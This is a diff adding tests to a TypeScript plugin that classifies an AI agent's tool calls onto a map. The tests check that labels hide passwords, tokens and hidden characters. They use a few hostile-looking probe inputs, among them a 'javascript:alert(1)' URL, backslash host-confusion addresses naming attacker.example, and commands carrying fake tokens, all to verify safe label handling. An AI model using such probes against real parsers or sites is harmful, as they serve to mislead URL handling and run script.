@@ -1,12 +1,19 @@
-import { expect, test } from 'claude-code/testing'
+import { expect, mock, test } from 'claude-code/testing'
 import type { TestBody } from 'claude-code/testing'
 
 import type { Board } from '../types'
 import type { Entry } from '../types'
 import { paintBraille, rowsOf, sumsFit } from './braille'
-import { COLOR_NAMES, STATIONS, TRAIL_FADE_MS, TRAIL_HOLD_MS, classify, clean, describeNow, drawMap, firstLine, foldRows, formatMs, keepNewest, memoryIds, nowParts, routeOf, setupFrom, shortModel, taskNotice, taskOf } from './map'
+import { COLOR_NAMES, STATIONS, TRAIL_FADE_MS, TRAIL_HOLD_MS, classify, clean, describeNow, drawMap, firstLine, foldRows, formatMs, formatTokens, keepNewest, memoryIds, nowParts, routeOf, setupFrom, shortModel, stopOf, taskNotice, taskOf } from './map'
+import { folderKey, idOf, newId, pathInOldKey } from './board'
+import { afterClose, isOff, openUnlessOff, setOff } from './closed'
+import type { Told } from './closed'
 import { hasGlyph } from './raster'
+import { parseMap } from './scene'
 import { stringsFor } from './text'
+
+// The tests of cost print their figures. The types a mod is checked against have no console, so the tests name it.
+declare const console: { log: (...args: unknown[]) => void }
 
 const PANE = {
   plugin: 'lot-map',
@@ -99,7 +106,6 @@ test('a command behind a wrapper is read as the command it runs', () => {
     'find . -exec make {} \;',
     'sudo make install',
     'command -v curl',
-    'npx tsc',
     'git -C dir status',
     'python -m http.server',
     'docker compose up',
@@ -262,6 +268,63 @@ test('serverStations ignores an entry whose station is unknown, or is memory, th
   expect(setupFrom({ serverStations: 7 }).serverStations.size).toBe(0)
 })
 
+test('commandStations puts a named command on the station the person chose, wherever the line runs it', () => {
+  const setup = setupFrom({ commandStations: ['agent-dispatch=agents', 'gh = skills'] })
+  const shell = (command: string, description = '') => classify('Bash', { command, description }, setup)
+  expect(shell('agent-dispatch wait 20260101-000000-order --json')).toEqual({ station: 'agents', label: 'agent-dispatch' })
+  // The row keeps the description Claude wrote for it, as any shell command does.
+  expect(shell('agent-dispatch wait 20260101-000000-order', 'Wait for the order')).toEqual({ station: 'agents', label: 'Wait for the order' })
+  // Wherever a command is found: behind another command, in a line handed to a shell, in a container, after `&&`.
+  expect(shell('sudo agent-dispatch submit --order order.md').station).toBe('agents')
+  expect(shell('env AGENT_DISPATCH_HOME=/tmp/home agent-dispatch status').station).toBe('agents')
+  expect(shell('bash -c "cd /tmp && agent-dispatch accept 20260101-000000-order"').station).toBe('agents')
+  expect(shell('docker exec box agent-dispatch status').station).toBe('agents')
+  expect(shell('cd /tmp && timeout 60 agent-dispatch redo 20260101-000000-order').station).toBe('agents')
+  // A name counts as it does in memoryCommands: the command, a script named for it, never a longer word.
+  expect(shell('python3 bin/agent-dispatch-wait.py 20260101-000000-order').station).toBe('agents')
+  expect(shell('agent-dispatcher run').station).toBe('shell')
+  expect(shell('echo agent-dispatch').station).toBe('shell')
+  // What the person sets wins over what the command's name says: gh reaches the network, and stays where it was put.
+  expect(shell('gh pr list').station).toBe('skills')
+  expect(classify('Bash', { command: 'gh pr list' }, setupFrom({})).station).toBe('web')
+  // PowerShell is read the same way.
+  expect(classify('PowerShell', { command: 'agent-dispatch.exe status' }, setup).station).toBe('agents')
+})
+
+test('a line that runs a placed command and another command that reaches the network goes to Network', () => {
+  const setup = setupFrom({ commandStations: ['agent-dispatch=agents', 'gh=agents'] })
+  const at = (command: string) => classify('Bash', { command }, setup).station
+  expect(at('agent-dispatch status && curl https://example.com/x')).toBe('web')
+  expect(at('agent-dispatch status; npm install left-pad')).toBe('web')
+  // Also where the other command sits in brackets, which the search for the network reads on its own.
+  expect(at('agent-dispatch submit --order "$(curl -s https://example.com/order.md)"')).toBe('web')
+  // A placed command that reaches the network by its own name stays where it was put, alone or beside another placed one.
+  expect(at('gh pr list')).toBe('agents')
+  expect(at('agent-dispatch status && gh pr list')).toBe('agents')
+  expect(at('echo "$(gh pr list)" && agent-dispatch status')).toBe('agents')
+  // A line with nothing else that reaches the network stays as well.
+  expect(at('agent-dispatch status && ls')).toBe('agents')
+})
+
+test('commandStations ignores an entry whose station is unknown, or is memory, the model or hooks', () => {
+  const odd = setupFrom({ commandStations: ['a=nowhere', 'b=memory', 'c=model', 'd=hooks', 'e=', '=files', 'no-equals', 'f=files'] })
+  expect([...odd.commandStations]).toEqual([['f', 'files']])
+  expect(classify('Bash', { command: 'a run' }, odd).station).toBe('shell')
+  expect(classify('Bash', { command: 'f run' }, odd).station).toBe('files')
+  expect(setupFrom({}).commandStations.size).toBe(0)
+  expect(setupFrom({ commandStations: 7 }).commandStations.size).toBe(0)
+  // A string works as well as a list.
+  expect([...setupFrom({ commandStations: 'one=agents, two = you' }).commandStations]).toEqual([['one', 'agents'], ['two', 'you']])
+})
+
+test('a command named in memoryCommands and in commandStations goes to Memory', () => {
+  const both = setupFrom({ memoryCommands: ['recall'], commandStations: ['recall=files', 'deploy=agents'] })
+  expect(classify('Bash', { command: 'recall search notes' }, both).station).toBe('memory')
+  // Memory is asked first for the whole line, so it wins when the line runs both.
+  expect(classify('Bash', { command: 'deploy now && recall add note' }, both).station).toBe('memory')
+  expect(classify('Bash', { command: 'deploy now' }, both).station).toBe('agents')
+})
+
 test('a server named in memoryServers and in serverStations goes to Memory', () => {
   const both = setupFrom({ memoryServers: ['recall'], serverStations: ['recall=files'] })
   expect(classify('mcp__recall__search', {}, both)).toEqual({ station: 'memory', label: 'search' })
@@ -289,9 +352,10 @@ test('labels never carry what was written or searched', () => {
 
 test('a password never reaches a label, even with a slash, a question mark or a hash in it', () => {
   const label = (url: string) => classify('WebFetch', { url }, SETUP).label
-  expect(label('https://user:pa/ss@host.com/x')).toBe('host.com')
-  expect(label('https://user:pa?ss@host.com')).toBe('host.com')
-  expect(label('https://user:p#w@host.com')).toBe('host.com')
+  // The mark that cuts a password short may as well begin a path or a query with an `@` in it: neither reading is shown.
+  expect(label('https://user:pa/ss@host.com/x')).toBe('https')
+  expect(label('https://user:pa?ss@host.com')).toBe('https')
+  expect(label('https://user:p#w@host.com')).toBe('https')
   expect(label('https://u:p%40ss@h.com')).toBe('h.com')
   expect(label('postgres://admin:hunter2@db.internal:5432/prod')).toBe('db.internal:5432')
   // A number after the colon may be a port or a password: neither reading is shown.
@@ -305,6 +369,54 @@ test('a password never reaches a label, even with a slash, a question mark or a 
   expect(label('https://[u:pa/ss@host.com/x')).toBe('https')
   expect(label('https://пример.рф/x')).toBe('пример.рф')
   expect(label('https://bad host/x')).toBe('https')
+})
+
+test('what follows an @ in a path, a query or an address with no host never reaches a label', () => {
+  const label = (url: string) => classify('WebFetch', { url }, SETUP).label
+  const inBrowser = (url: string) => classify('mcp__Claude_Browser__navigate', { url }, SETUP).label
+  // An empty port, a word for a port, and a password with a mark in it before a second `@`.
+  expect(label('https://example.com:/users/@private')).toBe('https')
+  expect(label('https://example.com:x/users/@private')).toBe('https')
+  expect(label('https://user:pa/ss@host.example/users/@private')).toBe('https')
+  expect(label('https://user:p?a=1@host.example/?email=alice@private.internal')).toBe('https')
+  expect(label('example.com:/users/@private')).toBe('')
+  // No host in these at all: the scheme is the name.
+  expect(label('mailto:alice@private.internal')).toBe('mailto')
+  expect(label('data:text/plain;a@private')).toBe('data')
+  expect(label('javascript:alert(1)//@private')).toBe('javascript')
+  expect(inBrowser('mailto:alice@private.internal')).toBe('mailto')
+  expect(inBrowser('about:blank')).toBe('about')
+  // An unknown word before the colon may be a login: it is not shown, and neither is what follows.
+  expect(label('alice:private@host.example/x')).toBe('')
+  expect(label('thing:a@private')).toBe('')
+  // What was read as a host before still is.
+  expect(label('https://example.com/users/@private')).toBe('example.com')
+  expect(label('https://user:word@host.example/users/@private')).toBe('host.example')
+  expect(label('localhost:3000/users/x')).toBe('localhost:3000')
+  expect(label('example.com:8080')).toBe('example.com:8080')
+  expect(label('https:/a.example/x')).toBe('a.example')
+  expect(label('https:a.example/x')).toBe('a.example')
+  expect(label('chrome://settings/x')).toBe('settings')
+})
+
+test('a name every object carries, like toString or constructor, is a name like any other: the call is seen and what it runs counts', () => {
+  const NAMES = ['toString', 'constructor', 'hasOwnProperty', 'valueOf', 'isPrototypeOf', '__proto__']
+  const at = (command: string) => classify('Bash', { command }, SETUP).station
+  for (const name of NAMES) {
+    // Not a command that runs another: the line is Shell's, not about files alone.
+    expect(`${name}: ${at(`${name} ls`)}`).toBe(`${name}: shell`)
+    // Not a command with subcommands either, however often it is repeated: the line is read, and the network command in it counts.
+    expect(`${name}: ${at(`${Array(7).fill(name).join(' ')}; curl https://a.example`)}`).toBe(`${name}: web`)
+    expect(`${name}: ${at(`${name} install x`)}`).toBe(`${name}: shell`)
+    // No place of the palette goes by such a name.
+    expect(`${name}: ${JSON.stringify(setupFrom({ colors: [`${name}=#ffffff`] }).colors)}`).toBe(`${name}: {}`)
+  }
+  // A drawing with such a tag is read to its end, and the tag is listed as one the painter does not know. A tag begins
+  // with a letter, so `__proto__` is no tag at all.
+  for (const name of NAMES.filter(one => /^[a-z]/i.test(one))) {
+    expect(parseMap(`<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 10 10"><${name} x="1"/><circle cx="5" cy="5" r="2"/></svg>`).unknown).toContain(`<${name}>`)
+  }
+  expect(Object.keys(COLOR_NAMES)).toContain('background')
 })
 
 test('a Windows path is read like any other: the last two parts, memory folders, command names', () => {
@@ -360,6 +472,21 @@ test('a label loses what a terminal would act on', () => {
   expect(clean('a\u001b[31mred\u0007 b')).toBe('a [31mred b')
   expect(clean('line\nnext\ttab')).toBe('line next tab')
   expect(clean('x\u202egnp.exe')).toBe('x gnp.exe')
+  // Characters that take no room, and the separators of lines and paragraphs.
+  for (const hidden of ['؜', '​', '­', ' ', ' ', '⁠', '﻿', '‎']) expect(clean(`git${hidden}hub`)).toBe('git hub')
+  // The joiners stay: an emoji of several parts and some scripts are written with them.
+  expect(clean('family \u{1f468}‍\u{1f469}‍\u{1f467} here')).toBe('family \u{1f468}‍\u{1f469}‍\u{1f467} here')
+  expect(clean('می‌خواهم')).toBe('می‌خواهم')
+  // A cut never leaves half a character.
+  expect(clean(`${'a'.repeat(118)}\u{1f600}\u{1f600}`)).toBe(`${'a'.repeat(118)}\u{1f600}\u{1f600}`)
+  const cutShort = clean(`${'a'.repeat(118)}\u{1f600}\u{1f600}\u{1f600}`)
+  expect(cutShort).toBe(`${'a'.repeat(118)}\u{1f600}…`)
+  expect(/[\ud800-\udbff](?![\udc00-\udfff])/.test(cutShort)).toBe(false)
+  expect([...clean('\u{1f600}'.repeat(200))].length).toBe(120)
+  expect(firstLine(`${'\u{1f600}'.repeat(100)}\nmore`)).toBe(`${'\u{1f600}'.repeat(71)}…`)
+  // The name of the core is cleaned and cut the same way.
+  expect(setupFrom({ coreName: 'HO‮ME​' }).core).toBe('HO ME')
+  expect(setupFrom({ coreName: '\u{1f600}'.repeat(20) }).core).toBe('\u{1f600}'.repeat(10))
   expect(clean('я'.repeat(200)).length).toBe(120)
 })
 
@@ -370,7 +497,29 @@ test('a time never shows a part as large as the next unit: no `1000 ms`, `60.0 s
   expect(formatMs(59_960, t)).toBe('1 min 0 s')
   expect(formatMs(89_400, t)).toBe('1 min 29 s')
   expect(formatMs(119_500, t)).toBe('2 min 0 s')
-  expect(formatMs(3_599_999, t)).toBe('60 min 0 s')
+  expect(formatMs(3_599_400, t)).toBe('59 min 59 s')
+})
+
+test('from an hour on a time reads in hours and whole minutes, in every language, and no part reaches the next unit', () => {
+  const t = stringsFor('en')
+  expect(formatMs(3_599_999, t)).toBe('1 h 0 min')
+  expect(formatMs(3_600_000, t)).toBe('1 h 0 min')
+  expect(formatMs(3_629_000, t)).toBe('1 h 0 min')
+  expect(formatMs(3_630_000, t)).toBe('1 h 1 min')
+  expect(formatMs(3_900_000, t)).toBe('1 h 5 min')
+  expect(formatMs(7_199_000, t)).toBe('2 h 0 min')
+  expect(formatMs(86_400_000, t)).toBe('24 h 0 min')
+  expect(formatMs(3_900_000, stringsFor('ru'))).toBe('1 ч 5 мин')
+  expect(formatMs(3_900_000, stringsFor('de'))).toBe('1 Std. 5 Min.')
+  for (const language of ['en', 'ru', 'es', 'fr', 'de', 'it', 'pt', 'pt-BR'] as const) {
+    // Every minute of two days: the minutes never read 60, and the unit before them is never `min` with seconds after.
+    for (let minute = 60; minute <= 2880; minute++) {
+      const written = formatMs(minute * 60_000 + 29_000, stringsFor(language))
+      const [hours, minutes] = written.match(/\d+/g)!.map(Number)
+      expect(hours).toBe(Math.floor(minute / 60))
+      expect(minutes).toBe(minute % 60)
+    }
+  }
 })
 
 test('hook helpers', () => {
@@ -383,7 +532,7 @@ test('hook helpers', () => {
   expect(stringsFor('en').stations.web).toBe('Network')
 })
 
-const LANGUAGES = ['en', 'ru', 'es', 'fr', 'de', 'it', 'pt'] as const
+const LANGUAGES = ['en', 'ru', 'es', 'fr', 'de', 'it', 'pt', 'pt-BR', 'vi'] as const
 
 test('every language has every word, in a table of its own', () => {
   const en = stringsFor('en')
@@ -427,7 +576,7 @@ test('the braille map has room for every station\'s name, whole and beside all i
   }
 })
 
-for (const [language, row] of [['es', 'Archivos  b/content.py'], ['fr', 'Fichiers   b/content.py'], ['de', 'Dateien    b/content.py'], ['it', 'File      b/content.py'], ['pt', 'Ficheiros b/content.py']] as const) {
+for (const [language, row] of [['es', 'Archivos  b/content.py'], ['fr', 'Fichiers   b/content.py'], ['de', 'Dateien    b/content.py'], ['it', 'File      b/content.py'], ['pt', 'Ficheiros b/content.py'], ['pt-BR', 'Arquivos  b/content.py'], ['vi', 'File     b/content.py']] as const) {
   test(`the pane speaks ${language}, its columns even`, { options: { language } }, async ($, on) => {
     on('clock.now', () => ({ value: 1_000_000 }))
     on('tool.call', () => ({ result: {} }))
@@ -643,6 +792,102 @@ test('a broken board never stops the tool', async ($, on) => {
   const ran = await $.tool.call({ tool: 'Read', file_path: '/a' })
   expect(ran.deny).toBeUndefined()
   expect(ran.result).toEqual({ ok: true })
+})
+
+test('the model\'s name is kept cleaned, as it is drawn: nothing but plain text is stored between sessions', async ($, on) => {
+  const kept = fakeStore(on as never)
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('session.start', (_, e) => ({ cwd: e.cwd }))
+  on('session.usage', () => ({ value: { startedAt: 0, context: { window: 1_000_000, percent: 1, tokens: 10_000 } } }) as never)
+  on('turn.step', async function* (_, e) {
+    return { turnId: e.turnId, index: e.index, answer: '', toolUses: [] } as never
+  })
+  await $.session.start({ cwd: '/w', surface: 'desktop', isInteractive: true })
+  for await (const _ of $.turn.step({ turnId: 't1', index: 0, model: `claude\u0007-x\n${'y'.repeat(200)}`, messageCount: 1 } as never)) void _
+  const stored = String(kept.get(`model:${folderKey('/w')}`))
+  expect(stored.length).toBeLessThanOrEqual(60)
+  expect(/[\u0000-\u001f]/.test(stored)).toBe(false)
+  expect(stored.startsWith('claude')).toBe(true)
+})
+
+test('two rows made at one moment never share an id, whatever the random part gives', () => {
+  // The same moment and the same random number, as under a clock and a chance that stand still: the count tells them apart.
+  const ids = Array.from({ length: 500 }, (_, count) => idOf(1_000_000, count, 0.5))
+  expect(new Set(ids).size).toBe(500)
+  // No two different triples read the same: the parts are held apart.
+  expect(idOf(36, 1, 0.5)).not.toBe(idOf(1, 37, 0.5))
+  // And the ids the mod makes count up by themselves.
+  const made = [newId(1_000_000), newId(1_000_000)].map(id => id.split('-')[1])
+  expect(made[0]).not.toBe(made[1])
+})
+
+test('a folder\'s mark stands for its path: sixteen hex digits, the same for the same path, and no path in it', () => {
+  const home = '/Users/someone/work/secret-project'
+  expect(folderKey(home)).toMatch(/^[0-9a-f]{16}$/)
+  expect(folderKey(home)).toBe(folderKey(home))
+  // Paths that differ by one character, by case, by a slash at the end; the empty one; a Windows one; one not in Latin letters.
+  const paths = [home, `${home}2`, home.toUpperCase(), `${home}/`, '', '/', 'C:\\Users\\someone\\work', '/Users/кто-то/работа', '/w', '/x']
+  expect(new Set(paths.map(folderKey)).size).toBe(paths.length)
+  // The two halves are two sums, not one written twice.
+  for (const path of paths) expect(folderKey(path).slice(0, 8)).not.toBe(folderKey(path).slice(8))
+  expect(pathInOldKey(`model:${home}`)).toBe(home)
+  expect(pathInOldKey(`model:${folderKey(home)}`)).toBeUndefined()
+  for (const other of ['mapZoom', 'paneMin', 'offSessions', 'model']) expect(pathInOldKey(other)).toBeUndefined()
+})
+
+test('no folder\'s path stays in the store: what an earlier version kept under a path is moved to the folder\'s mark, for every folder', { options: OWN }, async ($, on) => {
+  const kept = fakeStore(on as never)
+  const here = '/Users/someone/work/secret-project'
+  const there = '/Users/someone/other'
+  kept.set(`model:${here}`, 'claude-opus-5-5')
+  kept.set(`model:${there}`, `claude\u0007-x\n${'y'.repeat(200)}`)
+  kept.set('model:/Users/someone/third', { not: 'a name' })
+  kept.set('mapZoom', 0.75)
+  kept.set('paneMin', true)
+  kept.set('offSessions', ['s1'])
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('session.start', (_, e) => ({ cwd: e.cwd }))
+  on('turn.step', async function* () {
+    return { turnId: 't1', index: 0, answer: '', toolUses: [] } as never
+  })
+  await $.session.start({ cwd: here, surface: 'desktop', isInteractive: true })
+
+  expect([...kept.keys()].filter(key => /[/\\]/.test(key))).toEqual([])
+  expect([...kept.keys()].some(key => key.includes('someone'))).toBe(false)
+  expect(kept.get(`model:${folderKey(here)}`)).toBe('claude-opus-5-5')
+  const other = String(kept.get(`model:${folderKey(there)}`))
+  expect(other.length).toBeLessThanOrEqual(60)
+  expect(/[\u0000-\u001f]/.test(other)).toBe(false)
+  // What was no name is dropped with its key, and the rest of the store is as it was.
+  expect(kept.has(`model:${folderKey('/Users/someone/third')}`)).toBe(false)
+  expect(kept.get('mapZoom')).toBe(0.75)
+  expect(kept.get('paneMin')).toBe(true)
+  expect(kept.get('offSessions')).toEqual(['s1'])
+
+  // The model kept under the path is the one this session starts from: another one is a change, with a row.
+  for await (const _ of $.turn.step(stepOn('claude-fable-5-2'))) void _
+  const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  expect((await ui.find({ type: 'Text', text: /→/ }))?.text).toContain('opus 5.5 → fable 5.2')
+  await ui.unmount()
+  expect(kept.get(`model:${folderKey(here)}`)).toBe('claude-fable-5-2')
+})
+
+test('a store that cannot be listed still gives the last model, from the mark or from the path an earlier version used', { options: OWN }, async ($, on) => {
+  const kept = new Map<string, unknown>([['model:/w', 'claude-opus-5-5']])
+  on('store.get' as never, ((_: unknown, e: { key: string }) => ({ value: kept.get(e.key) })) as never)
+  on('store.set' as never, ((_: unknown, e: { key: string; value: unknown }) => (kept.set(e.key, e.value), { value: undefined })) as never)
+  on('store.keys' as never, (() => { throw new Error('no list') }) as never)
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('session.start', (_, e) => ({ cwd: e.cwd }))
+  on('turn.step', async function* () {
+    return { turnId: 't1', index: 0, answer: '', toolUses: [] } as never
+  })
+  await $.session.start({ cwd: '/w', surface: 'desktop', isInteractive: true })
+  for await (const _ of $.turn.step(stepOn('claude-fable-5-2'))) void _
+  const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  expect((await ui.find({ type: 'Text', text: /→/ }))?.text).toContain('opus 5.5 → fable 5.2')
+  await ui.unmount()
+  expect(kept.get(`model:${folderKey('/w')}`)).toBe('claude-fable-5-2')
 })
 
 test('what an earlier version stored is declined', { options: OWN }, async ($, on) => {
@@ -934,6 +1179,49 @@ test('the map paints its ground unless told to leave the surface showing', () =>
   expect(drawMap(board, 0, SETUP)).toMatch(ground)
 })
 
+test('with no description a shell line is named by its command and by nothing it sets, sends or keeps', () => {
+  const SECRET = 'SECRET123'
+  const read = (tool: string, command: string) => classify(tool, { command }, STRANGER)
+  // PowerShell: what is kept in a variable is a value, and the command is the next one.
+  expect(read('PowerShell', `$token = "ghp_${SECRET}"; Invoke-RestMethod https://api.github.com`)).toEqual({ station: 'web', label: 'Invoke-RestMethod' })
+  expect(read('PowerShell', `$env:API_KEY="sk-${SECRET}"; python app.py`)).toEqual({ station: 'shell', label: 'python' })
+  expect(read('PowerShell', `$headers = @{Authorization="Bearer ${SECRET}"}; irm https://x.io -Headers $headers`)).toEqual({ station: 'web', label: 'irm' })
+  expect(read('PowerShell', `$body = '{"password":"${SECRET}"}'; irm https://x.io -Body $body`)).toEqual({ station: 'web', label: 'irm' })
+  expect(read('PowerShell', `$n += "${SECRET}"; Get-Content f.txt`)).toEqual({ station: 'files', label: 'Get-Content' })
+  expect(read('PowerShell', `"${SECRET}" | Set-Content key.txt`).label).toBe('shell')
+  expect(read('PowerShell', `$token = "${SECRET}"`).label).toBe('shell')
+  expect(read('PowerShell', `[Environment]::SetEnvironmentVariable("K", "${SECRET}")`).label).toBe('shell')
+  // A result kept in a variable is still the command's, and a quoted path run with `&` is still its program.
+  expect(read('PowerShell', '$r = Invoke-RestMethod https://x.io')).toEqual({ station: 'web', label: 'Invoke-RestMethod' })
+  expect(read('PowerShell', '$text = Get-Content notes.txt')).toEqual({ station: 'files', label: 'Get-Content' })
+  expect(read('PowerShell', '& "C:\\Program Files\\Git\\cmd\\git.exe" push origin main')).toEqual({ station: 'web', label: 'git' })
+  expect(read('PowerShell', '(Get-Content notes.txt | Select-String todo)')).toEqual({ station: 'files', label: 'Get-Content' })
+  expect(read('PowerShell', '(make | Select-String error)').station).toBe('shell')
+  // A quoted word with no `&` gives no name, and what stands behind it is read all the same.
+  expect(read('PowerShell', '"C:\\Program Files\\Git\\cmd\\git.exe" push origin main')).toEqual({ station: 'web', label: 'shell' })
+  // The shell: a text sent in, an output sent away and an array's element set are no command.
+  expect(read('Bash', `<<<"ghp_${SECRET}" gh auth login --with-token`)).toEqual({ station: 'web', label: 'gh' })
+  expect(read('Bash', `<<< "ghp_${SECRET}" gh auth login --with-token`)).toEqual({ station: 'web', label: 'gh' })
+  expect(read('Bash', `TOKEN[0]=${SECRET} make deploy`)).toEqual({ station: 'shell', label: 'make' })
+  // A script of the person's own is no command the mod knows: it runs, and the label is the word shell.
+  expect(read('Bash', `TOKEN[0]=${SECRET} ./deploy.sh`)).toEqual({ station: 'shell', label: 'shell' })
+  expect(read('Bash', `TOKEN=${SECRET} KEYS[a]=${SECRET} 2>/dev/null make deploy`)).toEqual({ station: 'shell', label: 'make' })
+  expect(read('Bash', '2>/dev/null curl https://x.io')).toEqual({ station: 'web', label: 'curl' })
+  expect(read('Bash', '2> /dev/null >out.txt cat f.txt')).toEqual({ station: 'files', label: 'cat' })
+  expect(read('Bash', `TOKEN=${SECRET}`).label).toBe('shell')
+  // Whatever stands first, a label that is not shaped like a name is not shown.
+  for (const command of [`{"password":"${SECRET}"}`, `@${SECRET}`, `a=${SECRET}=b x`, `https://user:${SECRET}@a.b/x?q=1`, `[ -f ${SECRET} ] && ls`, `${SECRET}=1`, `$(${SECRET})`]) {
+    for (const tool of ['Bash', 'PowerShell']) expect(`${tool}: ${read(tool, command).label}`).not.toContain(SECRET)
+  }
+})
+
+test('a backslash ends the host, as a browser reads the address', () => {
+  expect(classify('WebFetch', { url: 'https://attacker.example\\@github.com/x' }, STRANGER).label).toBe('attacker.example')
+  expect(classify('WebFetch', { url: 'https://github.com\\@attacker.example/x' }, STRANGER).label).toBe('github.com')
+  expect(classify('WebFetch', { url: 'https://user:pw@host.com\\x@other.example' }, STRANGER).label).toBe('host.com')
+  expect(classify('mcp__Claude_Browser__navigate', { url: 'https://attacker.example\\@github.com/' }, STRANGER).label).toBe('attacker.example')
+})
+
 test('a quoted path with a space is one command, and a Windows program is read whatever its capitals', () => {
   const at = (command: string) => classify('Bash', { command }, SETUP).station
   const label = (command: string) => classify('Bash', { command }, SETUP).label
@@ -1104,6 +1392,90 @@ test('a background task that failed leaves a fault on its station', { options: O
   expect(source.split('font-weight="700"').length - 1).toBe(1)
 })
 
+test('a task that was stopped is read from the answer of the stop, for its id alone', () => {
+  expect(stopOf({ message: 'Successfully stopped task: b1 (make)', task_id: 'b1', task_type: 'local_bash', command: 'make' })).toBe('b1')
+  expect(stopOf({ task_id: 'a b <c>' })).toBeUndefined()
+  expect(stopOf({ taskId: 'b1' })).toBeUndefined()
+  expect(stopOf('b1')).toBeUndefined()
+  expect(stopOf(undefined)).toBeUndefined()
+})
+
+test('a background task stopped by hand leaves the map at once: no notification follows a stop', { options: OWN }, async ($, on) => {
+  on('clock.now', () => ({ value: 1_000_000 }))
+  const STOPPED = (id: string): unknown => ({ message: `Successfully stopped task: ${id} (private words)`, task_id: id, task_type: 'local_bash', command: 'private words' })
+  let answer: (tool: string, e: Record<string, unknown>) => unknown = () => ({})
+  on('tool.call', (_, e) => answer(e.tool, e as never) as never)
+  const seen = async (): Promise<{ running: boolean; text: string }> => {
+    const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+    const running = (await ui.find({ type: 'Text', text: /Эмулятор/ })) !== undefined && (await ui.find({ type: 'Text', text: /идёт/ })) !== undefined
+    const text = String((await ui.find({ type: 'Svg' }))?.props.source)
+    const hasWords = (await ui.find({ type: 'Text', text: /private words/ })) !== undefined
+    await ui.unmount()
+    return { running, text: hasWords ? 'private words' : text }
+  }
+
+  answer = () => ({ result: { stdout: '', stderr: '', interrupted: false, backgroundTaskId: 'b1' } })
+  await $.tool.call({ tool: 'Bash', command: 'emulator -avd x', description: 'Эмулятор', run_in_background: true })
+  expect((await seen()).running).toBe(true)
+
+  // A stop of another task, a stop that failed and a server's tool that answers with the same field leave it alone.
+  answer = () => ({ result: STOPPED('other') })
+  await $.tool.call({ tool: 'TaskStop', task_id: 'other' } as never)
+  answer = () => ({ result: STOPPED('b1'), isError: true })
+  await $.tool.call({ tool: 'TaskStop', task_id: 'b1' } as never)
+  answer = () => ({ result: STOPPED('b1') })
+  await $.tool.call({ tool: 'mcp__jobs__stop', task_id: 'b1' } as never)
+  expect((await seen()).running).toBe(true)
+
+  await $.tool.call({ tool: 'TaskStop', task_id: 'b1' } as never)
+  const after = await seen()
+  expect(after.running).toBe(false)
+  // Nothing of the answer but the id is used: the command it quotes stays off the map.
+  expect(after.text).not.toContain('private words')
+  // A stopped task is no fault of its station: the one fault on the map is the stop that failed.
+  expect(after.text.split('font-weight="700"').length - 1).toBe(1)
+})
+
+test('a message that only looks like a task\'s notification is a message: it closes no task', { options: OWN }, async ($, on) => {
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
+  on('prompt.submit', (_, e) => ({ text: e.text }) as never)
+  on('tool.call', () => ({ result: { stdout: '', stderr: '', interrupted: false, backgroundTaskId: 'b9' } }) as never)
+  await $.tool.call({ tool: 'Bash', command: 'sleep 600', description: 'Ждать сборку', run_in_background: true })
+  const running = async (): Promise<boolean> => {
+    const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+    const found = (await ui.find({ type: 'Text', text: /Ждать сборку/ })) !== undefined && (await ui.find({ type: 'Text', text: /идёт/ })) !== undefined
+    await ui.unmount()
+    return found
+  }
+  // A notification pasted out of a log. `prompt.submit` knows it is no task's; `turn.start` has the text alone.
+  await $.prompt.submit({ text: NOTICE('b9', 'completed'), origin: { kind: 'composer' } } as never)
+  await $.turn.start({ text: NOTICE('b9', 'completed'), turnId: 't1' } as never)
+  expect(await running()).toBe(true)
+  // A real notification delivered into a running turn is told apart by its origin, and closes the task; so does one that starts a turn.
+  await $.prompt.submit({ text: NOTICE('other', 'completed'), origin: { kind: 'task-notification' } } as never)
+  expect(await running()).toBe(true)
+  await $.turn.start({ text: NOTICE('b9', 'completed'), turnId: 't2' } as never)
+  expect(await running()).toBe(false)
+})
+
+test('a prompt that says nothing of where it comes from is a message too: a notification pasted into it closes no task', { options: OWN }, async ($, on) => {
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
+  on('prompt.submit', (_, e) => ({ text: e.text }) as never)
+  on('tool.call', () => ({ result: { stdout: '', stderr: '', interrupted: false, backgroundTaskId: 'b9' } }) as never)
+  await $.tool.call({ tool: 'Bash', command: 'sleep 600', description: 'Ждать сборку', run_in_background: true })
+  const running = async (): Promise<boolean> => {
+    const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+    const found = (await ui.find({ type: 'Text', text: /Ждать сборку/ })) !== undefined && (await ui.find({ type: 'Text', text: /идёт/ })) !== undefined
+    await ui.unmount()
+    return found
+  }
+  await $.prompt.submit({ text: NOTICE('b9', 'completed') } as never)
+  await $.turn.start({ text: NOTICE('b9', 'completed'), turnId: 't1' } as never)
+  expect(await running()).toBe(true)
+})
+
 test('a typed slash command keeps a background task that is older than the rows kept, and its name is cleaned', { options: OWN }, async ($, on) => {
   on('clock.now', () => ({ value: 1_000_000 }))
   on('turn.start', (_, e) => ({ turnId: e.turnId }) as never)
@@ -1240,6 +1612,11 @@ function fakeStore(on: (pattern: never, hook: never) => void): Map<string, unkno
   hook('store.get', (e: { key: string }) => ({ value: kept.get(e.key) }))
   hook('store.set', (e: { key: string; value: unknown }) => {
     kept.set(e.key, e.value)
+    return { value: undefined }
+  })
+  hook('store.keys', () => ({ value: [...kept.keys()] }))
+  hook('store.delete', (e: { key: string }) => {
+    kept.delete(e.key)
     return { value: undefined }
   })
   return kept
@@ -1434,6 +1811,83 @@ test('the bracket that closes a subshell is no part of its last command: `(cd su
   expect(stationOf('case $x in a) make ;; ls) make ;; esac')).toBe('shell')
 })
 
+test('a `case` is read by its branches: a pattern is no command, with `a|b)` too, and what each branch runs is', () => {
+  const labelOf = (command: string) => classify('Bash', { command }, STRANGER).label
+  expect(stationOf('case x in a|b) ls;; *) cat f;; esac')).toBe('files')
+  expect(labelOf('case x in a|b) ls;; *) cat f;; esac')).toBe('ls')
+  expect(stationOf('case $1 in a) ls ;; esac')).toBe('files')
